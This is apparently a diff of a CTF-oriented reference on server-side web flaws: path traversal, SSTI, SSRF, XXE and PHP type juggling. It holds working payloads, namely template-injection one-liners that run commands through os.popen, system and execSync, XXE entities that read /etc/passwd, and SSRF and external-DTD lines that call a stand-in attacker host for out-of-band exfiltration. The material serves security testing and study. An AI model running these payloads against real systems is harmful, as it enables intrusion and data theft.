@@ -3,6 +3,7 @@
 Use this reference for server-side web flaws that start from input crossing trust boundaries into templates, file operations, parsers, fetchers, interpreters, or internal APIs.
 
 ## Table of Contents
+
 - [Fast triage](#fast-triage)
 - [File and path handling](#file-and-path-handling)
 - [SSTI and expression injection](#ssti-and-expression-injection)
@@ -15,6 +16,7 @@ Use this reference for server-side web flaws that start from input crossing trus
 ## Fast triage
 
 Map server-side input by sink type:
+
 1. file read/include/template path
 2. template or expression renderer
 3. server-side fetcher / webhook / preview / importer
@@ -22,12 +24,14 @@ Map server-side input by sink type:
 5. shell, subprocess, or report/export job
 
 Then ask:
+
 - does input become code, path, URL, or query fragment?
 - what quiet oracle exists: error, body diff, timing, callback, file write?
 
 ## File and path handling
 
 First-line checks:
+
 - LFI / traversal in downloads, previews, logs, templates, reports
 - `php://filter` or wrapper support
 - recursive decode or normalization bypasses
@@ -52,6 +56,7 @@ Payload flavors worth cycling on filter surprises:
 ```
 
 Filesystem-layer footguns to remember:
+
 - Python `os.path.join('/app/public', '/etc/passwd')` returns `/etc/passwd` — an absolute right-hand arg discards the left.
 - `basename()` only strips directories; it does not filter hidden files in the same directory (`../db/.lock` still resolves).
 - Windows 8.3 short filenames (`FILEFO~1.EXT`) bypass path filters that check the long filename.
@@ -63,6 +68,7 @@ Filesystem-layer footguns to remember:
 Distinguish engine first, then payload.
 
 Engines seen in web CTFs:
+
 - Jinja2 / Flask
 - Twig
 - Mako
@@ -71,6 +77,7 @@ Engines seen in web CTFs:
 - Smarty / Thymeleaf / Vue server render paths
 
 Operator rule:
+
 - confirm evaluation with smallest expression,
 - identify available object graph,
 - pivot to file read or command exec only as needed.
@@ -78,7 +85,7 @@ Operator rule:
 **Engine fingerprinting from a single probe:**
 
 | Probe | Jinja2 | Twig | Mako | ERB |
-|-------|--------|------|------|-----|
+| ------- | -------- | ------ | ------ | ----- |
 | `{{7*7}}` | `49` | `49` | error | error |
 | `{{7*'7'}}` | `49` (int×str repeat error or 49) | `7777777` (string repeat) | error | error |
 | `${7*7}` | ignored | ignored | `49` | error |
@@ -89,21 +96,26 @@ Fast RCE per engine:
 ```jinja
 {{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}
 ```
+
 ```python
 # Mako (Python) — no sandbox, plain Python in ${...} or <% %>
 ${__import__('os').popen('id').read()}
 ```
+
 ```twig
 {{ ['id']|map('system')|join }}
 ```
+
 ```html
 <%- global.process.mainModule.require('child_process').execSync('id') %>   {# EJS #}
 ```
+
 ```erb
 <%= Sequel::DATABASES.first[:table].all %>   {# Sinatra ERB — global via Sequel bypasses sandbox variable-name filters #}
 ```
 
 **Filter-bypass patterns:**
+
 - Quote-blocking sanitizers on Jinja2: use `__dict__.update(key=value)` — keyword arguments need no quotes: `{{obj.__dict__.update(attr=value) or obj.name}}`.
 - **Python `str.format()` attribute traversal** (distinct from SSTI): when user input reaches `.format(obj)`, `{0.attr.subattr}` and `{0[key]}` leak arbitrary attributes without a template engine — check secrets, config, or `__globals__` reachable from a single passed object.
 - **Thymeleaf SpEL (Spring)**: shell often blocked, use pure Java: `${T(org.springframework.util.FileCopyUtils).copyToByteArray(new java.io.File("/flag.txt"))}`. Works in distroless containers with no shell.
@@ -111,6 +123,7 @@ ${__import__('os').popen('id').read()}
 ## SSRF and server-side fetchers
 
 Map every place the app fetches attacker-influenced URLs:
+
 - webhooks
 - previews
 - image/PDF/document renderers
@@ -118,6 +131,7 @@ Map every place the app fetches attacker-influenced URLs:
 - SSRF via redirects, header smuggling, alternative schemes, DNS rebinding
 
 High-value targets:
+
 - loopback services
 - metadata endpoints
 - Docker / K8s control APIs
@@ -132,6 +146,7 @@ High-value targets:
 ```
 
 **Parser-differential SSRF (fetcher vs validator):**
+
 - **PHP `parse_url()` `@` bypass**: `http://allowed.com@attacker.com/` — validator extracts `allowed.com` as host, curl connects to `attacker.com`.
 - **Double-`@` discrepancy** (distinct from single-`@`): `http://x:x@127.0.0.1:80@allowed.host/path` — `parse_url()` reports `allowed.host` while curl / libcurl connects to `127.0.0.1`. Try both when the app claims to whitelist by parsed host.
 - **DNS rebinding for TOCTOU**: <https://lock.cmpxchg8b.com/rebinder.html> — validator resolves once, fetcher resolves again after the TTL flips.
@@ -142,6 +157,7 @@ High-value targets:
 Keep a parser-first mindset.
 
 XXE:
+
 - inline entities
 - external DTDs for OOB
 - document upload formats like DOCX/XML containers
@@ -153,6 +169,7 @@ Baseline probe and PHP filter escalation:
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
 <root>&xxe;</root>
 ```
+
 ```xml
 <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/flag.txt">
 ```
@@ -162,6 +179,7 @@ Baseline probe and PHP filter escalation:
 - **External-DTD hosting** bypasses keyword filters that block inline entities — host the DTD off-target, reference it with `<!DOCTYPE root SYSTEM "http://attacker/x.dtd">`, and use OOB (DNS/HTTP callback) for blind extraction.
 
 GraphQL:
+
 - introspection
 - field-level auth gaps
 - batching, aliases, and nested object abuse
@@ -169,6 +187,7 @@ GraphQL:
 - subscription/WebSocket transport (`graphql-ws`, `subscriptions-transport-ws`): auth is bound at `connection_init.payload`, not per-message — check Origin enforcement, session takeover after upgrade, HTTP-layer WAF bypass via subscription payloads, and forbidden fields exposed only through the subscription schema
 
 Other parser classes:
+
 - XPath / XML injection
 - PHP variable variables
 - regex and uniqid misuse
@@ -177,6 +196,7 @@ Other parser classes:
 ## Type juggling and loose validation
 
 Still common in web CTFs:
+
 - PHP loose comparisons
 - `strcmp(array, string)` / NULL truthiness
 - JSON number vs string confusion
@@ -184,12 +204,13 @@ Still common in web CTFs:
 - leading-number integer casts
 
 Rule:
+
 - test `0`, `[]`, empty strings, arrays, scientific-notation magic values, and type-swapped JSON bodies.
 
 **PHP type-juggling cheatsheet** (loose `==` performs type coercion):
 
 | Payload | Compares to | Result |
-|---------|-------------|--------|
+| --------- | ------------- | -------- |
 | `0 == "any-non-numeric-string"` | strings without leading digits | `true` (< PHP 8) |
 | `"0e123" == "0e456"` | magic hashes (both parse as scientific) | `true` |
 | `strcmp([], "str")` | array vs string | `NULL` → passes `!strcmp()` |
@@ -201,6 +222,7 @@ Defense: `===`. Attack: send JSON integer / array / magic-hash values into field
 ## Command and query-adjacent injection
 
 Before full RCE, check smaller adjacent wins:
+
 - command wrappers with quoting mistakes
 - GraphQL resolver injection into internal calls
 - NoSQL / AQL fragments inside filters and merges
